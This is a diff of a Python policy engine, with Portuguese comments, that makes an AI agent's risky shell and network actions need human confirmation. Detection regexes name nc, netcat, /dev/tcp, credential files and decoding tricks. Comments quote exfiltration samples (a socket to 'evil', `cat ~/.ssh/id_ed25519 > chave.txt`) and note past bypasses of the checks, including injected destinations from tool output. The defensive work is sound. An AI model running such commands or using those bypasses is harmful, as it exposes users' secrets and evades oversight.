@@ -17,13 +17,14 @@ do projeto é fricção artificial e foi removida.
 """
 from __future__ import annotations
 
+import re
 from dataclasses import dataclass
 from pathlib import Path
 from typing import Optional
 
 from .contracts import Autonomy, Decision, RiskLevel
 from .routing import is_informational
-from .tools import _WRITE_COMMAND, _WRITE_REDIRECT, ToolSpec, effective_risk
+from .tools import _WRITE_COMMAND, _WRITE_REDIRECT, ToolSpec, _escapa, effective_risk
 
 
 @dataclass
@@ -35,6 +36,61 @@ class PolicyResult:
 
 # risco -> exige confirmação em autonomia STANDARD
 _CONFIRM_STANDARD = {RiskLevel.PRIVILEGED, RiskLevel.DESTRUCTIVE, RiskLevel.EXTERNAL}
+
+# Proveniência em AUTONOMOUS: destinos de rede e caminhos fora do workspace
+# têm de vir do pedido do utilizador (o único texto confiável da task).
+_DESTINO = re.compile(r'[a-z][a-z0-9+.-]*://([^\s/:?#@]+@)?([^\s/:?#\'"]+)'
+                      r'|[\w.+-]+@([\w-]+(?:\.[\w-]+)*\.[a-z][\w-]*)'
+                      r'|\b(\d{1,3}(?:\.\d{1,3}){3})\b'
+                      r'|/dev/(?:tcp|udp)/([^/\s]+)', re.I)
+_NET_ARG = re.compile(r'\b(?:ssh|nc|ncat|netcat|telnet|sftp)\s+(?:-\S+\s+)*([^\s;&|<>-]\S*)', re.I)
+_TRANSFERE = re.compile(r'\b(?:curl|wget|scp|rsync|sftp)\b', re.I)
+_OPACO = re.compile(r'\$|`|base64|xxd|\\x[0-9a-f]{2}|printf', re.I)
+# capacidade de rede sem ser um cliente de rede reconhecido por _EXTERNAL
+# (verifier: `python3 -c "socket…connect(('evil',80))"`, `cat x > /dev/tcp/h/p`)
+_REDE = re.compile(r'/dev/(?:tcp|udp)/|\bsocket\b|urllib|\brequests\.|http\.client|httpx'
+                   r'|aiohttp|\bfetch\(|net/http|IO::Socket|Net::|\bopen-uri\b', re.I)
+# destino implícito (remote/registry configurado): o pedido tem de nomear a
+# acção de saída, ou cada pacote que entra (código de terceiros que corre aqui)
+_SAIDA = re.compile(r'\b(?:git\s+push|(?:docker|podman|buildah)\s+(?:image\s+)?push'
+                    r'|(?:npm|cargo|uv)\s+publish|twine\s+upload'
+                    r'|gh\s+(?:release|repo|gist|pr|issue)\s+create'
+                    r'|(?:aws\s+s3|gsutil|rclone)\s+(?:cp|sync|mv|rsync|copy|move)|az\s+storage)\b', re.I)
+_INSTALA = re.compile(r'\b(?:pip[\d.]*\s+(?:-\S+\s+)*install|pipx\s+install|npm\s+(?:i|install|add)'
+                      r'|yarn\s+add|pnpm\s+(?:add|install|i)|uv\s+(?:add|tool\s+install|pip\s+install)'
+                      r'|cargo\s+install|gem\s+install|go\s+(?:install|get)|ollama\s+pull'
+                      r'|helm\s+install)\b([^;&|]*)', re.I)
+# Closeout §12: `cat ~/.ssh/id_ed25519 > chave.txt` corria sem confirmação em
+# AUTONOMOUS (o caminho vinha do pedido) e em STANDARD (leitura + escrita local).
+# Armazéns de credenciais pedem sempre confirmação humana, em qualquer modo.
+# Heurístico: globs e expansão do shell (`~/.s*/id*`) não são apanhados.
+# Heurístico: descodificação em runtime de argumentos (base64, hex, \x, rot13, chr()).
+_DESCODIFICA = re.compile(r'b64decode|base64\s+(?:-\w*d|--decode)|xxd\s+-\w*r|\\x[0-9a-f]{2}'
+                          r'|fromhex|unhexlify|codecs\.decode|rot_?13|\bchr\(|\batob\('
+                          r'|openssl\b[^|;&\n]*\s-d\b|Buffer\.from\([^)]*[\'"](?:base64|hex)|\bpack\W+H\*', re.I)
+_CREDENCIAIS = re.compile(r'(?<![\w-])\.(?:ssh|gnupg|aws|azure|kube|password-store|netrc|pgpass'
+                          r'|git-credentials|pypirc)(?![\w.-])|\bid_(?:rsa|ed25519|ecdsa|dsa)\b'
+                          r'|/etc/(?:g?shadow|sudoers)\b', re.I)
+_FORA = re.compile(r'(?:^|(?<=[\s=:(<>,]))(?:~|/)\S*|\S*\.\.\S*')
+
+
+def _verbos_saida(cmd: str) -> tuple:
+    """Palavras que, no pedido, autorizam esta saída: o verbo (push/publish) ou,
+    em gh e nos clientes de storage, o objecto/serviço nomeado."""
+    c = cmd.lower().split()
+    if "push" in c:
+        return ("push",)
+    if "publish" in c or "upload" in c:
+        return ("publish", "publica", "upload")
+    return (c[1],) if c[0] == "gh" else (c[0], c[0] + " " + c[1])
+
+
+def _menciona(pedido: str, alvo: str, caminho: bool = False) -> bool:
+    """`alvo` aparece no pedido como token inteiro, não como substring: o
+    destino é escolhido por quem propõe a acção, e `ample.com` é substring de
+    `example.com`. Num caminho, um prefixo também não conta (`/tmp/a` ≠ `/tmp/a/b`)."""
+    fim = r"(?![\w-]|[./]\w)" if caminho else r"(?![\w-]|\.\w)"
+    return re.search(r"(?<![\w.-])" + re.escape(alvo.lower()) + fim, pedido) is not None
 
 
 class PolicyEngine:
@@ -115,13 +171,87 @@ class PolicyEngine:
         except OSError:
             return False
 
+    def _sem_origem_no_pedido(self, spec: ToolSpec, args: dict, risk: RiskLevel,
+                              wd: Optional[Path], task) -> str:
+        """Primeiro alvo externo da acção que o pedido do utilizador não nomeia
+        ('' se todos vêm do pedido). EXTERNAL: destinos de rede (URL, host, IP,
+        email) em qualquer argumento; destino opaco ($, backticks, base64) nunca
+        se ancora. `run` PRIVILEGED/DESTRUCTIVE: caminhos fora do workspace.
+        Determinístico: o que o modelo diz sobre a acção não entra aqui."""
+        if risk.rank < RiskLevel.PRIVILEGED.rank:
+            return ""
+        pedido = str(getattr(task, "request", "") or "").lower()
+
+        def _escalares(v):
+            if isinstance(v, dict):
+                v = list(v.values())
+            if isinstance(v, (list, tuple)):
+                return " ".join(_escalares(x) for x in v)
+            return str(v) if isinstance(v, (str, int, float)) else ""
+        texto = _escalares(args)
+        if spec.name == "run":
+            texto = texto.replace("'", "").replace('"', "")
+        rede = risk == RiskLevel.EXTERNAL or (spec.name == "run" and _REDE.search(texto))
+        if rede:
+            if spec.name == "run" and _OPACO.search(texto):
+                return "destino externo opaco"
+            alvos = [next(g for g in m.groups()[1:] if g) for m in _DESTINO.finditer(texto)]
+            alvos += [m.group(1).split("@")[-1] for m in _NET_ARG.finditer(texto)]
+            if spec.name == "run" and not alvos and (_TRANSFERE.search(texto) or _REDE.search(texto)):
+                return "destino externo não identificado"
+            for alvo in alvos:
+                if not _menciona(pedido, alvo):
+                    return f"destino externo {alvo!r}"
+        if spec.name == "run":
+            for m in _SAIDA.finditer(texto):
+                if not any(_menciona(pedido, v) for v in _verbos_saida(m.group(0))):
+                    return f"saída implícita {m.group(0)!r}"
+        if spec.name == "run" and risk == RiskLevel.EXTERNAL:
+            for m in _INSTALA.finditer(texto):
+                toks = m.group(1).split()
+                for i, tok in enumerate(toks):
+                    ficheiro = i and toks[i - 1] in ("-r", "-c", "-e", "--requirement",
+                                                    "--constraint", "--editable")
+                    if (ficheiro or tok.startswith(("-", ".", "/"))
+                            or (wd is not None and (Path(wd) / tok).exists())):
+                        continue
+                    nome = re.split(r"[<>=!~\[;]|@(?=[^/]*$)", tok)[0].lower()
+                    if nome and not _menciona(pedido, nome):
+                        return f"pacote {tok!r}"
+        if spec.name == "run" and _escapa(texto, wd):
+            if "$" in texto or "`" in texto:
+                return "caminho fora do workspace por expansão do shell"
+            for tok in [m.group(0) for m in _FORA.finditer(texto)
+                        if not (m.group(0).startswith("//") and texto[m.start() - 1:m.start()] == ":")] + re.findall(r"[^\s;&|<>=]*/\S*", texto):
+                if (tok.startswith("/dev/") or "://" in tok or not _escapa(tok, wd)
+                        or _menciona(pedido, tok, caminho=True)):
+                    continue
+                return f"caminho fora do workspace {tok!r}"
+        return ""
+
     def decide(self, spec: ToolSpec, args: dict, autonomy: Autonomy,
                wd: Optional[Path] = None, task=None) -> PolicyResult:
         risk = effective_risk(spec, args, wd)
         outside = self._outside_workspace(spec, args, wd)
+        m = _CREDENCIAIS.search(" ".join(str(v) for v in args.values()))
+        if m:
+            return PolicyResult(Decision.CONFIRM, risk,
+                                f"acede a credenciais ({m.group(0)}): exige confirmação em qualquer modo")
+        # Closeout §15: um caminho descodificado em runtime (`open(b64decode('L3Jv...'))`,
+        # `base64 -d | xargs cat`) não é visível a _CREDENCIAIS nem a _escapa, em
+        # nenhum modo. Descodificação num `run` não se ancora: confirmação humana.
+        if spec.name == "run" and _DESCODIFICA.search(str(args.get("command", ""))):
+            return PolicyResult(Decision.CONFIRM, risk,
+                                "argumento opaco (descodificado em runtime): exige confirmação")
 
-        # AUTONOMOUS (opt-in explícito): corre tudo, sem parar.
+        # AUTONOMOUS (opt-in explícito): corre tudo, sem parar, excepto o que
+        # sai do workspace sem vir do pedido do utilizador. Uma skill, documento,
+        # memória ou output de tool pode PROPOR um destino; não o autoriza.
         if autonomy == Autonomy.AUTONOMOUS:
+            sem_origem = self._sem_origem_no_pedido(spec, args, risk, wd, task)
+            if sem_origem:
+                return PolicyResult(Decision.CONFIRM, risk,
+                                    f"autonomia não cobre {sem_origem}: não vem do pedido do utilizador")
             return PolicyResult(Decision.ALLOW, risk, "autonomia total (opt-in)")
 
         # CAUTIOUS: só READ_ONLY corre sozinho; tudo com efeito confirma.
